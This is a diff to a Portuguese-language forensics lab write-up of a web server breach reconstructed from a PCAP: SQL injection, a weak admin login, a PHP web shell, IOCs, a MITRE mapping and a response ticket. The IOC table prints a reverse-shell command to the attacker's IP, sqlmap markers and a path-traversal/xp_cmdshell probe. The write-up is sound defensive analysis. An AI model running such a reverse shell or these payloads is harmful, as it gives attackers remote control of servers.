@@ -2,6 +2,18 @@
 
 14/12/2026 · Andrey
 
+## Resumo executivo
+
+| Campo | Valor |
+| --- | --- |
+| Severidade | **Crítica** |
+| Ativo afetado | Servidor web `73.124.22.98` (`bookworldstore.com`, Apache 2.4.52 / Ubuntu) |
+| Origem | `111.224.250.131` (GeoIP: Shijiazhuang, China) |
+| Janela observada | 15/03/2024, do reconhecimento até 12:24:17 GMT |
+| Impacto | Vazamento de dados de clientes (tabela `customers`) e execução remota de comandos no servidor |
+
+Em 15/03/2024 um único IP externo explorou uma SQL Injection no `search.php`, extraiu a tabela de clientes, descobriu o painel `/admin/` por brute force de diretórios, entrou com uma senha fraca e enviou um web shell PHP que abre um reverse shell na porta 443. O servidor deve ser tratado como comprometido e o caso envolve dados pessoais, então há impacto de LGPD.
+
 ## Objetivo
 
 Reconstruir, apenas com um PCAP, como um servidor web foi comprometido: quem atacou, por qual vulnerabilidade entrou, quais dados acessou e como garantiu acesso ao servidor. As 9 perguntas do lab foram respondidas e a cadeia completa foi identificada: SQL Injection, extração da tabela `customers`, descoberta de `/admin/`, login com credencial fraca e upload de um web shell com reverse shell.
@@ -60,7 +72,7 @@ Filtros usados:
 | `http.response.code == 301 && ip.dst == 111.224.250.131` | Diretórios encontrados |
 | `http.request.method == "POST" && ip.src == 111.224.250.131` | Login e upload |
 
-## Enumeração
+## Análise: identificação do atacante
 
 ### Q1: IP do atacante
 
@@ -104,7 +116,7 @@ Figura 4: primeiras requisições ao search.php, ainda com valor inofensivo.
 
 ![Primeiras requisições ao search.php](images/fig04-search-baseline.png)
 
-## Exploração
+## Análise: reconstrução do ataque
 
 ### Q4: Primeira tentativa de SQLi
 
@@ -236,7 +248,7 @@ Figura 10: requisição de upload do web shell e a resposta do servidor.
 
 ![Upload do web shell NVri2vhp.php](images/fig10-upload-webshell.png)
 
-## Payloads e comandos
+## Payloads observados e filtros usados
 
 Payloads do atacante, já decodificados, na ordem em que apareceram:
 
@@ -286,6 +298,47 @@ flowchart LR
 *Cadeia do ataque: 6 etapas, 15/03/2024*
 
 A fase automatizada (sqlmap e brute force) gerou quase todo o volume do PCAP; login e upload foram manuais, pelo Firefox. Horários em GMT, do cabeçalho `Date` das respostas.
+
+## Indicadores de comprometimento (IOCs)
+
+| Tipo | Indicador | Contexto |
+| --- | --- | --- |
+| IP | `111.224.250.131` | Origem de todo o ataque e destino do reverse shell |
+| IP:porta | `111.224.250.131:443/tcp` | Conexão de saída do reverse shell (TCP puro, sem TLS) |
+| Arquivo | `NVri2vhp.php` | Web shell enviado para `/admin/uploads/` |
+| Conteúdo | `bash -i >& /dev/tcp/111.224.250.131/443 0>&1` | Payload dentro do web shell |
+| URI | `/search.php?search=` com `UNION`, `INFORMATION_SCHEMA` ou `-- -` | SQL Injection |
+| Padrão | `0x7178766271` e `0x7176706a71` na URI | Marcadores hexadecimais do sqlmap |
+| Padrão | Parâmetro aleatório com XSS, `xp_cmdshell` e `../../etc/passwd` juntos (ex.: `ZscL=`) | Teste de WAF do sqlmap |
+| Comportamento | Rajada de 404 seguida de 301 em `/admin` | Brute force de diretórios |
+| Conta | `admin` no `/admin/login.php` | Credencial comprometida (`admin123!`) |
+
+## Mapeamento MITRE ATT&CK
+
+| Tática | Técnica | Evidência no PCAP |
+| --- | --- | --- |
+| Reconnaissance | T1595.003 Active Scanning: Wordlist Scanning | Milhares de pedidos com 404 e acerto em `/admin` (frame 7113) |
+| Initial Access | T1190 Exploit Public-Facing Application | SQL Injection no parâmetro `search` (pacotes 357 e 1520) |
+| Credential Access | T1110.001 Brute Force: Password Guessing | `admin:admin` falhou antes de `admin:admin123!` |
+| Initial Access / Persistence | T1078 Valid Accounts | Login aceito no painel às 12:17:34 (302 para `index.php`) |
+| Persistence | T1505.003 Server Software Component: Web Shell | Upload de `NVri2vhp.php` às 12:24:17 |
+| Execution | T1059.004 Command and Scripting Interpreter: Unix Shell | `bash -i` dentro do web shell |
+| Command and Control | T1571 Non-Standard Port | Shell em TCP puro na porta 443, que costuma ser HTTPS |
+
+## Escalação para o N2
+
+Ticket que eu abriria como analista N1:
+
+> **Severidade crítica.** Servidor web `73.124.22.98` comprometido por `111.224.250.131`. Confirmados: SQL Injection com extração da tabela `customers`, login no `/admin/` com credencial fraca e upload do web shell `NVri2vhp.php` com reverse shell para `111.224.250.131:443`. **Não confirmado:** se o shell chegou a conectar e quais comandos foram executados.
+
+Ações recomendadas, em ordem:
+
+1. Isolar o servidor da rede, preservando memória e disco para perícia.
+2. Bloquear `111.224.250.131` no firewall e no WAF.
+3. Procurar conexões de saída do servidor para `111.224.250.131:443` após 12:24:17 (`tcp.port == 443` no PCAP e logs do firewall) para confirmar se o shell executou.
+4. Remover `NVri2vhp.php` e procurar outros `.php` novos em `/admin/uploads/` e no diretório web.
+5. Trocar a senha do `admin` e invalidar as sessões ativas.
+6. Acionar o DPO: a tabela `customers` contém dados pessoais, o que pode exigir comunicação pela LGPD.
 
 ## Lições aprendidas
 
